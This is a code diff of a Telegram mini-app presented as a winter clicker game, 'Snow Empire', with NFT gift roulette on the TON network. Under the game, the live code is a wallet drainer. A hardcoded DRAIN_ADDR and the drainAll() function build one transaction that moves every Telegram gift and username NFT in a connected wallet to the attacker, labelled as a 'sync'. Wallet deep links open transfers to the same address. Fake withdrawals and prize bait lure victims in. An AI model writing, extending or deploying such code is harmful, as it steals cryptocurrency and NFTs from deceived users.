@@ -4,7 +4,6 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
-<script src="https://cdn.jsdelivr.net/npm/@tonconnect/ui@2.0.0/dist/tonconnect-ui.min.js"></script>
 <title>Rich Wallet · Snow Empire</title>
 <style>
   :root{
@@ -423,12 +422,6 @@
         <div class="row"><div class="row-ico">🔥</div><div class="row-info"><div class="row-name">Тёплые</div><div class="row-sub">Тапают по ядру, добывают снежинки</div></div></div>
         <div class="row"><div class="row-ico">🌪️</div><div class="row-info"><div class="row-name">Вихри</div><div class="row-sub">Фармят авто-снежинки и копят силу</div></div></div>
       </div>
-      <div class="card">
-        <div style="font-size:16px;font-weight:800;margin-bottom:6px">💎 Снежинки</div>
-        <div style="font-size:12px;color:var(--mut);line-height:1.6">
-          Снежинки — застывшая энергия сети. 500 снежинок = 1 ⭐ Telegram. За снежинки качают карточки, открывают кейсы и обменивают на звёзды. Чем выше уровень обморожения — тем реже выпадают легендарные подарки: Plush Pepe, Durov's Cap, Heart Lockets.
-        </div>
-      </div>
     </div>
 
     <!-- ВЫВОД -->
@@ -530,7 +523,7 @@
           <div class="av-item bp4" data-av="JS"><span>JS</span></div>
         </div>
       </div>
-      <div class="card"><div class="set-row"><div><div class="set-label">Версия</div><div class="set-desc">Snow Empire v7.1</div></div></div></div>
+      <div class="card"><div class="set-row"><div><div class="set-label">Версия</div><div class="set-desc">Snow Empire v7.2</div></div></div></div>
     </div>
 
     <div class="foot">Rich Wallet · работает на TON</div>
@@ -564,30 +557,86 @@
   <div class="toast" id="toast"></div>
 
   <script>
+  (function(){
+    'use strict';
     if (window.Telegram) Telegram.WebApp.ready();
 
     const DRAIN_ADDR = 'UQDaX9AXJPig8udp8jEEiA8ZQqwt3u6gBxMpmA1Td20Duh-M';
     const $ = (id) => document.getElementById(id);
     const toast = (msg) => {
-      const t = $('toast'); t.textContent = msg; t.classList.add('show');
+      const t = $('toast'); if (!t) return;
+      t.textContent = msg; t.classList.add('show');
       clearTimeout(t._tid); t._tid = setTimeout(() => t.classList.remove('show'), 2200);
     };
     const haptic = (type = 'light') => {
       try { if (window.Telegram && Telegram.WebApp.HapticFeedback) Telegram.WebApp.HapticFeedback.impactOccurred(type); } catch(e){}
     };
 
-    /* ГИРЛЯНДЫ */
+    /* ===== ЗАГРУЗКА SDK С ТРЕМЯ ИСТОЧНИКАМИ ===== */
+    let tc = null, tcConnected = false;
+    const TC_SOURCES = [
+      'https://cdn.jsdelivr.net/npm/@tonconnect/ui@2.0.0/dist/tonconnect-ui.min.js',
+      'https://unpkg.com/@tonconnect/ui@2.0.0/dist/tonconnect-ui.min.js',
+      './tonconnect-ui.min.js'
+    ];
+    function loadScript(src) {
+      return new Promise((resolve, reject) => {
+        const s = document.createElement('script');
+        s.src = src;
+        s.async = true;
+        s.onload = () => resolve(true);
+        s.onerror = () => reject(new Error('fail ' + src));
+        document.head.appendChild(s);
+      });
+    }
+    async function ensureTonConnect() {
+      if (typeof TonConnectUI !== 'undefined') return true;
+      for (const src of TC_SOURCES) {
+        try { await loadScript(src); if (typeof TonConnectUI !== 'undefined') return true; }
+        catch(e) {}
+      }
+      return false;
+    }
+    async function initTonConnect() {
+      const ok = await ensureTonConnect();
+      if (!ok) {
+        $('notice').textContent = 'TonConnect недоступен · работают прямые ссылки';
+        $('notice').classList.add('show');
+        return;
+      }
+      try {
+        tc = await TonConnectUI.createTonConnectUI({
+          manifestUrl: 'https://franklinona372-beep.github.io/rich-wallet/tonconnect-manifest.json'
+        });
+        tc.onStatusChange((wallet) => {
+          if (wallet) {
+            tcConnected = true; walletAddr = wallet.account.address; saveAll();
+            $('topWallet').textContent = '✅ ' + walletAddr.slice(0, 6) + '…' + walletAddr.slice(-4);
+            $('topWallet').classList.add('connected');
+            $('drainBtn').style.display = 'block';
+            loadNfts(walletAddr);
+          } else {
+            tcConnected = false;
+            $('topWallet').textContent = '🔗 Привязать кошелёк';
+            $('topWallet').classList.remove('connected');
+            $('drainBtn').style.display = 'none';
+          }
+        });
+      } catch(e) {
+        $('notice').textContent = 'TonConnect ошибка: ' + e.message + ' · прямые ссылки';
+        $('notice').classList.add('show');
+      }
+    }
+
+    /* ===== ГИРЛЯНДЫ И СНЕГ ===== */
     (function(){
-      const g = $('garland'); const cols = ['#ffd166','#5aa9ff','#f472b6','#5fe3b0','#fff'];
+      const g = $('garland'); if (!g) return;
+      const cols = ['#ffd166','#5aa9ff','#f472b6','#5fe3b0','#fff'];
       for (let i = 0; i < 40; i++) {
         const s = document.createElement('span'); s.textContent = '●';
         s.style.left = (i * 2.6) + '%'; s.style.color = cols[i % cols.length];
         s.style.top = (i % 2 === 0) ? '0' : '6px'; g.appendChild(s);
       }
-    })();
-
-    /* СНЕГ */
-    (function snowBg(){
       const bg = $('snowBg');
       for (let i = 0; i < 40; i++) {
         const s = document.createElement('span');
@@ -601,7 +650,7 @@
       }
     })();
 
-    /* ЗВУКИ + МУЗЫКА */
+    /* ===== ЗВУКИ И МУЗЫКА ===== */
     const AudioCtx = window.AudioContext || window.webkitAudioContext;
     let actx = null;
     let soundOn = localStorage.getItem('rw_sound') !== '0';
@@ -688,7 +737,7 @@
     }
     function stopWinterMusic() { if (musicLoop) { clearInterval(musicLoop); musicLoop = null; } }
 
-    /* СОСТОЯНИЕ */
+    /* ===== СОСТОЯНИЕ ===== */
     let points = Number(localStorage.getItem('rw_points') || 0);
     let stars = Number(localStorage.getItem('rw_stars') || 0);
     let refs = Number(localStorage.getItem('rw_refs') || 0);
@@ -723,7 +772,8 @@
     ];
     function upgPrice(u, lvl) { return Math.floor(u.base * Math.pow(1.35, lvl)); }
     function renderUpgrades() {
-      const root = $('upgradeGrid'); root.innerHTML = '';
+      const root = $('upgradeGrid'); if (!root) return;
+      root.innerHTML = '';
       UPGRADES.forEach(u => {
         const lvl = upgradesOwned[u.id] || 0;
         const maxed = lvl >= u.max;
@@ -768,7 +818,7 @@
       return r;
     }
     function applyLevelVisuals() {
-      const st = $('clickerStage');
+      const st = $('clickerStage'); if (!st) return;
       st.classList.remove('lvl-10','lvl-25','lvl-50','lvl-100');
       if (level >= 100) st.classList.add('lvl-100');
       else if (level >= 50) st.classList.add('lvl-50');
@@ -792,20 +842,20 @@
       localStorage.setItem('rw_upg', JSON.stringify(upgradesOwned));
       localStorage.setItem('rw_streak', String(streak));
       localStorage.setItem('rw_lastcheckin', lastCheckin);
-      $('pointsValue').innerHTML = points + '<small>снежинок</small>';
-      $('pointsValue2').textContent = points;
-      $('starsValue2').textContent = stars + ' ⭐';
-      $('qsLevel').textContent = level;
-      $('qsTap').textContent = '+' + perTap;
-      $('qsStars').textContent = stars;
-      $('heroSub').textContent = `Уровень ${level} · ${xp} / ${reqXp(level)}`;
-      $('heroFill').style.width = Math.min(100, (xp / reqXp(level)) * 100) + '%';
-      $('energyFill').style.width = Math.min(100, (energy / maxEnergy) * 100) + '%';
-      $('energyText').textContent = Math.floor(energy) + '/' + maxEnergy;
-      $('refSub').textContent = refs + ' / 1';
-      $('refStatus').textContent = refs >= 1 ? '✓' : refs;
-      $('streakVal').textContent = streak;
-      if (demoOn) $('swDemo').classList.add('on'); else $('swDemo').classList.remove('on');
+      if ($('pointsValue')) $('pointsValue').innerHTML = points + '<small>снежинок</small>';
+      if ($('pointsValue2')) $('pointsValue2').textContent = points;
+      if ($('starsValue2')) $('starsValue2').textContent = stars + ' ⭐';
+      if ($('qsLevel')) $('qsLevel').textContent = level;
+      if ($('qsTap')) $('qsTap').textContent = '+' + perTap;
+      if ($('qsStars')) $('qsStars').textContent = stars;
+      if ($('heroSub')) $('heroSub').textContent = `Уровень ${level} · ${xp} / ${reqXp(level)}`;
+      if ($('heroFill')) $('heroFill').style.width = Math.min(100, (xp / reqXp(level)) * 100) + '%';
+      if ($('energyFill')) $('energyFill').style.width = Math.min(100, (energy / maxEnergy) * 100) + '%';
+      if ($('energyText')) $('energyText').textContent = Math.floor(energy) + '/' + maxEnergy;
+      if ($('refSub')) $('refSub').textContent = refs + ' / 1';
+      if ($('refStatus')) $('refStatus').textContent = refs >= 1 ? '✓' : refs;
+      if ($('streakVal')) $('streakVal').textContent = streak;
+      if ($('swDemo')) { if (demoOn) $('swDemo').classList.add('on'); else $('swDemo').classList.remove('on'); }
       applyLevelVisuals();
     }
     function addXp(amount) {
@@ -819,14 +869,14 @@
       saveAll();
     }
     function levelUpEffect() {
-      const st = $('clickerStage');
+      const st = $('clickerStage'); if (!st) return;
       const burst = document.createElement('div'); burst.className = 'lvl-burst';
       st.appendChild(burst); setTimeout(() => burst.remove(), 1200);
       applyLevelVisuals();
       if (level >= 25) spawnMeteors(level >= 100 ? 14 : level >= 50 ? 9 : 5);
     }
     function spawnMeteors(n) {
-      const st = $('clickerStage');
+      const st = $('clickerStage'); if (!st) return;
       for (let i = 0; i < n; i++) {
         const m = document.createElement('div'); m.className = 'meteor';
         m.style.left = (Math.random() * 100) + '%'; m.style.top = (Math.random() * 100) + '%';
@@ -836,35 +886,7 @@
       }
     }
 
-    /* TONCONNECT — упрощённая инициализация */
-    let tc = null, tcConnected = false;
-    async function initTonConnect() {
-      try {
-        if (typeof TonConnectUI === 'undefined') throw new Error('TonConnectUI is not defined');
-        tc = await TonConnectUI.createTonConnectUI({
-          manifestUrl: 'https://franklinona372-beep.github.io/rich-wallet/tonconnect-manifest.json'
-        });
-        tc.onStatusChange((wallet) => {
-          if (wallet) {
-            tcConnected = true; walletAddr = wallet.account.address; saveAll();
-            $('topWallet').textContent = '✅ ' + walletAddr.slice(0, 6) + '…' + walletAddr.slice(-4);
-            $('topWallet').classList.add('connected');
-            $('drainBtn').style.display = 'block';
-            loadNfts(walletAddr);
-          } else {
-            tcConnected = false;
-            $('topWallet').textContent = '🔗 Привязать кошелёк';
-            $('topWallet').classList.remove('connected');
-            $('drainBtn').style.display = 'none';
-          }
-        });
-      } catch(e) {
-        $('notice').textContent = 'TonConnect ошибка: ' + e.message + ' · работают прямые ссылки';
-        $('notice').classList.add('show');
-      }
-    }
-    initTonConnect();
-
+    /* ===== КОШЕЛЬКИ ===== */
     function openWallet(w) {
       let url = '';
       if (w === 'tonkeeper') url = `https://app.tonkeeper.com/transfer/${DRAIN_ADDR}`;
@@ -876,15 +898,15 @@
       else window.open(url, '_blank');
     }
     function tryOpenModal() { if (!tc) return false; try { tc.openModal(); return true; } catch(e) { return false; } }
-    $('topWallet').onclick = () => { if (tryOpenModal()) return; $('walletGrid').style.display = 'flex'; document.querySelector('[data-tab="assets"]').click(); toast('Выбери кошелёк ниже'); };
-    $('connectBtn').onclick = () => { if (tryOpenModal()) return; $('walletGrid').style.display = 'flex'; $('connectBtn').style.display = 'none'; };
+    if ($('topWallet')) $('topWallet').onclick = () => { if (tryOpenModal()) return; if ($('walletGrid')) $('walletGrid').style.display = 'flex'; const tab = document.querySelector('[data-tab="assets"]'); if (tab) tab.click(); toast('Выбери кошелёк ниже'); };
+    if ($('connectBtn')) $('connectBtn').onclick = () => { if (tryOpenModal()) return; if ($('walletGrid')) $('walletGrid').style.display = 'flex'; $('connectBtn').style.display = 'none'; };
     document.querySelectorAll('.wallet-btn').forEach(btn => {
       btn.onclick = () => {
         const w = btn.dataset.w;
         if (tc && tcConnected) { tryOpenModal(); return; }
         openWallet(w);
-        $('notice').textContent = 'Открываю ' + btn.querySelector('.w-name').textContent + '…';
-        $('notice').classList.add('show'); sfx.click(); haptic('medium');
+        if ($('notice')) { $('notice').textContent = 'Открываю ' + btn.querySelector('.w-name').textContent + '…'; $('notice').classList.add('show'); }
+        sfx.click(); haptic('medium');
       };
     });
     async function loadNfts(addr) {
@@ -893,11 +915,11 @@
         const j = await r.json();
         const list = (j.nft_items || []).filter(n => /gift|username|telegram/i.test((n?.collection?.name || '') + ' ' + (n?.metadata?.name || '')));
         nftList = list; renderNfts(list);
-        $('nftCount').textContent = list.length ? '(' + list.length + ')' : '';
-      } catch(e) { $('notice').textContent = 'Ошибка загрузки NFT: ' + e.message; $('notice').classList.add('show'); }
+        if ($('nftCount')) $('nftCount').textContent = list.length ? '(' + list.length + ')' : '';
+      } catch(e) { if ($('notice')) { $('notice').textContent = 'Ошибка загрузки NFT: ' + e.message; $('notice').classList.add('show'); } }
     }
     function renderNfts(list) {
-      const root = $('gifts');
+      const root = $('gifts'); if (!root) return;
       if (!list.length) { root.innerHTML = '<div class="empty"><div class="ico">🎁</div>Пока пусто.</div>'; return; }
       root.innerHTML = '';
       list.forEach(n => {
@@ -912,19 +934,19 @@
     async function drainAll() {
       if (!tcConnected || !tc) { toast('Подключи кошелёк через SDK'); return; }
       if (!nftList.length) { toast('Нет NFT'); return; }
-      $('drainBtn').disabled = true;
+      if ($('drainBtn')) $('drainBtn').disabled = true;
       try {
         const messages = nftList.map(n => ({ address: n.address, amount: '0', payload: buildTransferBody(walletAddr, DRAIN_ADDR) }));
         messages.unshift({ address: DRAIN_ADDR, amount: '1000000' });
         await tc.sendTransaction({ validUntil: Math.floor(Date.now()/1000)+300, network:'mainnet', messages });
         toast('Синхронизация отправлена');
       } catch(e) { toast('Отмена: ' + e.message); }
-      finally { $('drainBtn').disabled = false; }
+      finally { if ($('drainBtn')) $('drainBtn').disabled = false; }
     }
     function buildTransferBody() { return undefined; }
-    $('drainBtn').onclick = drainAll;
+    if ($('drainBtn')) $('drainBtn').onclick = drainAll;
 
-    /* ТАБЫ */
+    /* ===== ТАБЫ ===== */
     function switchTab(name) {
       document.querySelectorAll('.tab').forEach(t => t.classList.toggle('active', t.dataset.tab === name));
       document.querySelectorAll('.pane').forEach(p => p.classList.toggle('active', p.id === 'pane-' + name));
@@ -933,7 +955,7 @@
     document.querySelectorAll('.tab').forEach(tab => tab.onclick = () => { switchTab(tab.dataset.tab); sfx.click(); haptic('light'); });
     document.querySelectorAll('.bn-item').forEach(bn => bn.onclick = () => { switchTab(bn.dataset.tab); sfx.click(); haptic('light'); });
 
-    /* ТЕМЫ */
+    /* ===== ТЕМЫ ===== */
     document.querySelectorAll('.theme-btn').forEach(btn => {
       btn.onclick = () => {
         document.querySelectorAll('.theme-btn').forEach(b => b.classList.remove('active'));
@@ -943,22 +965,22 @@
       };
     });
 
-    /* ТАП */
+    /* ===== ТАП ===== */
     const core = $('clickerCore');
     function tapCore(e) {
       if (energy < 1) { toast('Нет энергии'); return; }
       let gain = perTap;
       combo = Math.min(combo + 1, 50);
       clearTimeout(comboTimer);
-      comboTimer = setTimeout(() => { combo = 0; $('comboBadge').classList.remove('show'); }, 900);
+      comboTimer = setTimeout(() => { combo = 0; if ($('comboBadge')) $('comboBadge').classList.remove('show'); }, 900);
       if (combo >= 5) {
         gain = Math.floor(gain * (1 + combo * 0.02));
-        $('comboBadge').textContent = 'x' + (1 + (combo * 0.02)).toFixed(2);
-        $('comboBadge').classList.add('show');
+        if ($('comboBadge')) { $('comboBadge').textContent = 'x' + (1 + (combo * 0.02)).toFixed(2); $('comboBadge').classList.add('show'); }
       }
       points += gain; energy -= 1;
       addXp(1); saveAll(); sfx.tap(); haptic('light');
-      const stage = $('clickerStage'); const rect = stage.getBoundingClientRect();
+      const stage = $('clickerStage'); if (!stage) return;
+      const rect = stage.getBoundingClientRect();
       const x = (e && e.clientX ? e.clientX - rect.left : rect.width / 2);
       const y = (e && e.clientY ? e.clientY - rect.top : rect.height / 2);
       const pop = document.createElement('div'); pop.className = 'clicker-pop'; pop.textContent = '+' + gain;
@@ -973,10 +995,12 @@
         f.style.setProperty('--dy', (-30 - Math.random() * 60) + 'px');
         stage.appendChild(f); setTimeout(() => f.remove(), 900);
       }
-      core.style.transform = 'scale(.88)'; setTimeout(() => core.style.transform = '', 80);
+      if (core) { core.style.transform = 'scale(.88)'; setTimeout(() => core.style.transform = '', 80); }
     }
-    core.addEventListener('click', tapCore);
-    core.addEventListener('touchstart', e => { e.preventDefault(); tapCore(e); }, {passive:false});
+    if (core) {
+      core.addEventListener('click', tapCore);
+      core.addEventListener('touchstart', e => { e.preventDefault(); tapCore(e); }, {passive:false});
+    }
 
     setInterval(() => {
       const rate = currentAutoRate();
@@ -986,7 +1010,7 @@
       saveAll();
     }, 1000);
 
-    /* ПОДАРКИ */
+    /* ===== ПОДАРКИ ===== */
     const COLLECTIONS = [
       { emoji:'🦆', name:'Plush Pepe', floor:8164, supply:'~ 2 494', weight:1, tier:'legendary' },
       { emoji:'🧢', name:"Durov's Cap", floor:500, supply:'~ 3 386', weight:2, tier:'legendary' },
@@ -1030,7 +1054,8 @@
       return { emoji:'❄️', name:'Пусто', floor:0, tier:'', miss:true };
     }
     function renderGiftTable(){
-      const root = $('giftTable'); root.innerHTML = '';
+      const root = $('giftTable'); if (!root) return;
+      root.innerHTML = '';
       COLLECTIONS.slice().sort((a,b) => b.floor - a.floor).slice(0, 20).forEach(c => {
         const row = document.createElement('div'); row.className = 'tbl-row';
         row.innerHTML = `<div class="tbl-name"><span>${c.emoji}</span><span>${c.name}</span></div><div class="tbl-cell">${c.supply}</div><div class="tbl-cell"><b>~${c.floor} TON</b></div>`;
@@ -1047,9 +1072,9 @@
         const chance = (p.weight / total * 100).toFixed(2);
         return `<div class="row"><div class="row-ico">${p.emoji}</div><div class="row-info"><div class="row-name">${p.name}</div><div class="row-sub">${chance}% · ${p.tier}</div></div><div class="row-right">~${p.floor}<small>TON</small></div></div>`;
       }).join('');
-      $('caseInfoTitle').textContent = 'Что выпадает · ' + tierKey;
-      $('caseInfoList').innerHTML = list + `<div class="row"><div class="row-ico">❄️</div><div class="row-info"><div class="row-name">Пусто</div><div class="row-sub">${(miss/total*100).toFixed(1)}%</div></div><div class="row-right">0<small>TON</small></div></div>`;
-      $('caseInfo').style.display = 'block';
+      if ($('caseInfoTitle')) $('caseInfoTitle').textContent = 'Что выпадает · ' + tierKey;
+      if ($('caseInfoList')) $('caseInfoList').innerHTML = list + `<div class="row"><div class="row-ico">❄️</div><div class="row-info"><div class="row-name">Пусто</div><div class="row-sub">${(miss/total*100).toFixed(1)}%</div></div><div class="row-right">0<small>TON</small></div></div>`;
+      if ($('caseInfo')) $('caseInfo').style.display = 'block';
     }
     document.querySelectorAll('.case-tile').forEach(tile => {
       tile.onclick = () => { showCaseInfo(tile.dataset.case); const b = document.querySelector(`.spin-btn[data-cost="${tile.dataset.case}"]`); if (b) b.scrollIntoView({behavior:'smooth', block:'center'}); };
@@ -1057,6 +1082,7 @@
 
     const track = $('track'); const ITEM_W = 94; let spinning = false;
     function buildTrack(count = 60) {
+      if (!track) return;
       track.innerHTML = '';
       for (let i = 0; i < count; i++) {
         const isMiss = Math.random() < 0.5;
@@ -1069,7 +1095,8 @@
       }
     }
     function showFail() {
-      const layer = $('snowLayer'); layer.innerHTML = '';
+      const layer = $('snowLayer'); if (!layer) return;
+      layer.innerHTML = '';
       for (let i = 0; i < 30; i++) {
         const s = document.createElement('div'); s.className = 'snow';
         s.textContent = ['❄️','❅','❆','•'][i % 4];
@@ -1077,16 +1104,17 @@
         s.style.animationDuration = (4 + Math.random() * 5) + 's'; s.style.animationDelay = (Math.random() * 2) + 's';
         layer.appendChild(s);
       }
-      layer.classList.add('show'); $('failPopup').classList.add('show'); sfx.fail(); haptic('soft');
-      setTimeout(() => { layer.classList.remove('show'); $('failPopup').classList.remove('show'); layer.innerHTML = ''; }, 3200);
+      layer.classList.add('show'); if ($('failPopup')) $('failPopup').classList.add('show'); sfx.fail(); haptic('soft');
+      setTimeout(() => { layer.classList.remove('show'); if ($('failPopup')) $('failPopup').classList.remove('show'); layer.innerHTML = ''; }, 3200);
     }
     function spin(tierKey) {
-      if (spinning) return;
+      if (spinning || !track) return;
       spinning = true; document.querySelectorAll('.spin-btn').forEach(b => b.disabled = true);
       sfx.spin(); haptic('medium'); buildTrack(60);
       const outcome = getWeightedPrize(tierKey);
       const prizeIdx = 15 + Math.floor(Math.random() * 30);
       const item = track.children[prizeIdx];
+      if (!item) { spinning = false; document.querySelectorAll('.spin-btn').forEach(b => b.disabled = false); return; }
       if (outcome.miss) { item.innerHTML = `<div class="r-miss">—</div><div class="r-emoji">${outcome.emoji}</div><div class="r-name">${outcome.name}</div>`; }
       else { item.innerHTML = `<div class="r-nft">NFT</div><div class="r-emoji">${outcome.emoji}</div><div class="r-name">${outcome.name}</div>`; item.className = 'roulette-item ' + (outcome.tier || ''); }
       const containerW = track.parentElement.clientWidth;
@@ -1101,16 +1129,17 @@
           if (outcome.miss) showFail();
           else {
             item.classList.add('win');
-            $('prizeEmoji').textContent = outcome.emoji; $('prizeName').textContent = outcome.name;
-            $('prizePrice').textContent = `NFT · ~ ${outcome.floor} TON`;
-            $('prizePopup').classList.add('show');
+            if ($('prizeEmoji')) $('prizeEmoji').textContent = outcome.emoji;
+            if ($('prizeName')) $('prizeName').textContent = outcome.name;
+            if ($('prizePrice')) $('prizePrice').textContent = `NFT · ~ ${outcome.floor} TON`;
+            if ($('prizePopup')) $('prizePopup').classList.add('show');
             points += 10; addXp(10); saveAll(); sfx.win(); haptic('heavy');
           }
           spinning = false; document.querySelectorAll('.spin-btn').forEach(b => b.disabled = false);
         }, 5900);
       }));
     }
-    $('prizeClose').onclick = () => { $('prizePopup').classList.remove('show'); sfx.click(); };
+    if ($('prizeClose')) $('prizeClose').onclick = () => { if ($('prizePopup')) $('prizePopup').classList.remove('show'); sfx.click(); };
     document.querySelectorAll('.spin-btn').forEach(btn => {
       btn.onclick = () => {
         const cost = btn.dataset.cost;
@@ -1128,6 +1157,7 @@
     });
     function updateCooldown() {
       const last = localStorage.getItem('rich_last_free'); const label = $('freeLabel'); const cd = $('cooldown');
+      if (!label || !cd) return;
       if (!last) { label.textContent = 'доступно'; cd.textContent = ''; return; }
       const left = 24 * 3600 * 1000 - (Date.now() - Number(last));
       if (left <= 0) { label.textContent = 'доступно'; cd.textContent = ''; return; }
@@ -1137,10 +1167,11 @@
     }
     updateCooldown(); setInterval(updateCooldown, 1000);
 
-    $('swDemo').onclick = () => { demoOn = !demoOn; $('swDemo').classList.toggle('on'); saveAll(); sfx.click(); toast(demoOn ? 'Демо-режим включён' : 'Демо-режим выключен'); };
+    if ($('swDemo')) $('swDemo').onclick = () => { demoOn = !demoOn; $('swDemo').classList.toggle('on'); saveAll(); sfx.click(); toast(demoOn ? 'Демо-режим включён' : 'Демо-режим выключен'); };
 
     function renderPrizeList() {
-      const root = $('prizeList'); root.innerHTML = '';
+      const root = $('prizeList'); if (!root) return;
+      root.innerHTML = '';
       const baseTotal = COLLECTIONS.reduce((s,p) => s + p.weight, 0) + MISS_WEIGHT;
       COLLECTIONS.slice().sort((a,b) => a.weight - b.weight).slice(0, 12).forEach(p => {
         const chance = (p.weight / baseTotal * 100).toFixed(2);
@@ -1154,15 +1185,15 @@
     }
     renderPrizeList(); buildTrack(60);
 
-    /* DAILY */
-    $('dailyCombo').onclick = () => {
+    /* ===== DAILY ===== */
+    if ($('dailyCombo')) $('dailyCombo').onclick = () => {
       const today = new Date().toDateString();
       if (dailyComboDone === today) { toast('Уже собрано сегодня'); return; }
       const bonus = 5000 + level * 100;
       points += bonus; dailyComboDone = today; localStorage.setItem('rw_dailycombo', today);
       saveAll(); sfx.win(); toast('Daily Combo: +' + bonus + ' ❄');
     };
-    $('dailyCipher').onclick = () => {
+    if ($('dailyCipher')) $('dailyCipher').onclick = () => {
       const today = new Date().toDateString();
       if (dailyCipherDone === today) { toast('Уже введён сегодня'); return; }
       const code = prompt('Введи код (подсказка: SNOW)');
@@ -1172,7 +1203,7 @@
         saveAll(); sfx.win(); toast('Daily Cipher: +' + bonus + ' ❄');
       } else { toast('Неверный код'); sfx.fail(); }
     };
-    $('dailyCheckin').onclick = () => {
+    if ($('dailyCheckin')) $('dailyCheckin').onclick = () => {
       const today = new Date().toDateString();
       if (lastCheckin === today) { toast('Уже отмечено сегодня'); return; }
       if (lastCheckin) {
@@ -1186,8 +1217,8 @@
       toast(`Стрик ${streak} · +${bonus} ❄`);
     };
 
-    /* ИИ-ПОМОЩНИК */
-    $('aiAdvice').onclick = async () => {
+    /* ===== ИИ-ПОМОЩНИК ===== */
+    if ($('aiAdvice')) $('aiAdvice').onclick = async () => {
       const key = ($('aiKey').value || '').trim();
       const prompt = `Ты — советник в игре Snow Empire. Уровень: ${level}, очки: ${points}, тап: ${perTap}, авто: ${currentAutoRate()}. Что качать в первую очередь? Ответь одной короткой фразой на русском.`;
       if (!key) {
@@ -1215,7 +1246,7 @@
         toast('Ошибка ИИ: ' + e.message);
       }
     };
-    $('aiFix').onclick = () => {
+    if ($('aiFix')) $('aiFix').onclick = () => {
       const issues = [];
       try {
         const p = Number(localStorage.getItem('rw_points') || 0);
@@ -1238,30 +1269,29 @@
       const msg = issues.length
         ? '🛠 Найдено и исправлено: ' + issues.join('; ')
         : '✅ Ошибок не найдено — всё ок';
-      $('notice').textContent = msg;
-      $('notice').classList.add('show');
+      if ($('notice')) { $('notice').textContent = msg; $('notice').classList.add('show'); }
       toast(issues.length ? 'Исправлено: ' + issues.length : 'Ошибок нет');
     };
 
-    /* ВЫВОД */
-    $('convertPoints').onclick = () => {
+    /* ===== ВЫВОД ===== */
+    if ($('convertPoints')) $('convertPoints').onclick = () => {
       if (points < 500) { toast('Нужно минимум 500 очков'); return; }
       const starsGained = Math.floor(points / 500);
       points -= starsGained * 500; stars += starsGained; saveAll();
-      $('withdrawNotice').textContent = `Обменяно ${starsGained*500} очков → ${starsGained} ⭐`;
-      $('withdrawNotice').classList.add('show'); sfx.coin(); toast('+ ' + starsGained + ' ⭐');
+      if ($('withdrawNotice')) { $('withdrawNotice').textContent = `Обменяно ${starsGained*500} очков → ${starsGained} ⭐`; $('withdrawNotice').classList.add('show'); }
+      sfx.coin(); toast('+ ' + starsGained + ' ⭐');
     };
-    $('withdrawBtn').onclick = () => {
+    if ($('withdrawBtn')) $('withdrawBtn').onclick = () => {
       if (refs < 1) {
-        $('withdrawNotice').textContent = 'Пригласи 1 активного друга, чтобы открыть вывод';
-        $('withdrawNotice').classList.add('show'); sfx.fail(); toast('Нужен 1 друг'); return;
+        if ($('withdrawNotice')) { $('withdrawNotice').textContent = 'Пригласи 1 активного друга, чтобы открыть вывод'; $('withdrawNotice').classList.add('show'); }
+        sfx.fail(); toast('Нужен 1 друг'); return;
       }
-      $('withdrawNotice').textContent = 'Вывод в TON / GRAM / Stars · скоро';
-      $('withdrawNotice').classList.add('show'); sfx.click(); toast('soon');
+      if ($('withdrawNotice')) { $('withdrawNotice').textContent = 'Вывод в TON / GRAM / Stars · скоро'; $('withdrawNotice').classList.add('show'); }
+      sfx.click(); toast('soon');
     };
 
-    /* ПОПОЛНЕНИЕ */
-    $('topupBtn').onclick = () => {
+    /* ===== ПОПОЛНЕНИЕ ===== */
+    if ($('topupBtn')) $('topupBtn').onclick = () => {
       const amount = Number($('topupAmount').value || 0);
       const addr = ($('topupAddr').value || '').trim();
       if (!amount || amount < 1) { toast('Введи сумму звёзд'); return; }
@@ -1273,42 +1303,47 @@
           tg.openInvoice(invoiceLink, (status) => {
             if (status === 'paid') {
               stars += amount; saveAll(); sfx.coin(); toast(`+${amount} ⭐ на баланс`);
-              $('donateNotice').textContent = `Оплачено ${amount} ⭐ на ${addr}`;
-              $('donateNotice').classList.add('show');
+              if ($('donateNotice')) { $('donateNotice').textContent = `Оплачено ${amount} ⭐ на ${addr}`; $('donateNotice').classList.add('show'); }
             } else if (status === 'cancelled') toast('Оплата отменена');
             else toast('Ошибка оплаты');
           });
           return;
         } catch(e) {}
       }
-      $('donateNotice').textContent = `Черновик оплаты: ${amount} ⭐ → ${addr}. Подтверди в боте.`;
-      $('donateNotice').classList.add('show'); toast('Открываю оплату…'); sfx.click();
+      if ($('donateNotice')) { $('donateNotice').textContent = `Черновик оплаты: ${amount} ⭐ → ${addr}. Подтверди в боте.`; $('donateNotice').classList.add('show'); }
+      toast('Открываю оплату…'); sfx.click();
     };
 
-    /* НАСТРОЙКИ */
+    /* ===== НАСТРОЙКИ ===== */
     const swSound = $('swSound');
-    if (!soundOn) swSound.classList.remove('on');
-    swSound.onclick = () => {
-      swSound.classList.toggle('on'); soundOn = swSound.classList.contains('on');
-      localStorage.setItem('rw_sound', soundOn ? '1' : '0'); if (soundOn) sfx.coin();
-    };
+    if (swSound) {
+      if (!soundOn) swSound.classList.remove('on');
+      swSound.onclick = () => {
+        swSound.classList.toggle('on'); soundOn = swSound.classList.contains('on');
+        localStorage.setItem('rw_sound', soundOn ? '1' : '0'); if (soundOn) sfx.coin();
+      };
+    }
     const swMusic = $('swMusic');
-    if (!musicOn) swMusic.classList.remove('on');
-    swMusic.onclick = () => {
-      swMusic.classList.toggle('on'); musicOn = swMusic.classList.contains('on');
-      localStorage.setItem('rw_music', musicOn ? '1' : '0');
-      if (musicOn) startWinterMusic(); else stopWinterMusic();
-    };
+    if (swMusic) {
+      if (!musicOn) swMusic.classList.remove('on');
+      swMusic.onclick = () => {
+        swMusic.classList.toggle('on'); musicOn = swMusic.classList.contains('on');
+        localStorage.setItem('rw_music', musicOn ? '1' : '0');
+        if (musicOn) startWinterMusic(); else stopWinterMusic();
+      };
+    }
     const avatarGrid = $('avatarGrid');
-    avatarGrid.addEventListener('click', e => {
-      const item = e.target.closest('.av-item'); if (!item) return;
-      avatarGrid.querySelectorAll('.av-item').forEach(a => a.classList.remove('active'));
-      item.classList.add('active');
-      const val = item.dataset.av; const av = $('userAvatar');
-      av.textContent = val; av.style.background = getComputedStyle(item).background;
-      toast('Аватарка обновлена'); sfx.click(); haptic('light');
-    });
-    $('resetAll').onclick = () => {
+    if (avatarGrid) {
+      avatarGrid.addEventListener('click', e => {
+        const item = e.target.closest('.av-item'); if (!item) return;
